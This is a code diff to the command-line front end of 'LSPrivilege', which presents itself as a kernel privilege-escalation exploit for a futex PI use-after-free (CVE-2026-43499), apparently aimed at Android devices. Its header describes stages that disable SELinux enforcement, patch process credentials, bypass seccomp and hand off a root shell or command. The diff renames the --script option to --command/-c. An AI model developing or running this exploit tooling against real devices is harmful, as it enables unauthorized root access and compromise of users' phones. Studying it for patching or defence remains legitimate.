@@ -2,7 +2,7 @@
  * LSPrivilege — CVE-2026-43499 futex PI UAF exploit
  *
  * W1: SELinux permissive -> W2: patch cred fields in place -> W3: seccomp bypass ->
- * root handoff: interactive shell or custom --script command.
+ * root handoff: interactive shell or custom --command command.
  *
  * This translation unit is the thin adapter: parse, run the stage sequence and
  * map the outcome to the process exit code. Setup, attack primitives, victim
@@ -168,7 +168,7 @@ int main(int argc, char **argv) {
         bool file_logging = false;
         bool no_perf_chain = false;
         const char *shell_context = nullptr;
-        const char *script = nullptr;
+        const char *command = nullptr;
         const char *prebuilt_path = nullptr;
         const char *dump_dir = nullptr;
         const char *manager_package = nullptr;
@@ -177,8 +177,10 @@ int main(int argc, char **argv) {
                 app_call = true;
             } else if (std::string_view(argv[i]) == "--pixel4") {
                 builtin_pixel4 = true;
-            } else if (std::string_view(argv[i]) == "--script" && i + 1 < argc) {
-                script = argv[++i];
+            } else if ((std::string_view(argv[i]) == "--command" ||
+                        std::string_view(argv[i]) == "-c") &&
+                       i + 1 < argc) {
+                command = argv[++i];
             } else if (std::string_view(argv[i]) == "--log-file") {
                 file_logging = true;
             } else if (std::string_view(argv[i]) == "--context" && i + 1 < argc) {
@@ -197,7 +199,7 @@ int main(int argc, char **argv) {
                 manager_package = argv[++i];
             } else {
                 pr_error("usage: %s [--pixel4 | --lsprivilege-app-call | --load-prebuilt-profile <bin>]"
-                " [--script <command>] [--context <context>] [--log-file] [--no-perf]"
+                " [--command <command>|-c <command>] [--context <context>] [--log-file] [--no-perf]"
                 " [--dump-kernel-log <dir>] [--manager-package <pkg>]"
                 " [--force-attack] [--enable-status-record]\n", argv[0]);
                 return 1;
@@ -247,8 +249,8 @@ int main(int argc, char **argv) {
 
         auto &session = session::g_exploit_session;
         session.runtime.file_logging = file_logging;
-        session.runtime.script_mode = script != nullptr;
-        if (script != nullptr) session.runtime.script = script;
+        session.runtime.script_mode = command != nullptr;
+        if (command != nullptr) session.runtime.script = command;
         session.runtime.no_perf_chain = no_perf_chain;
         if (shell_context != nullptr) session.runtime.shell_context = shell_context;
         if (manager_package != nullptr) session.runtime.manager_package = manager_package;
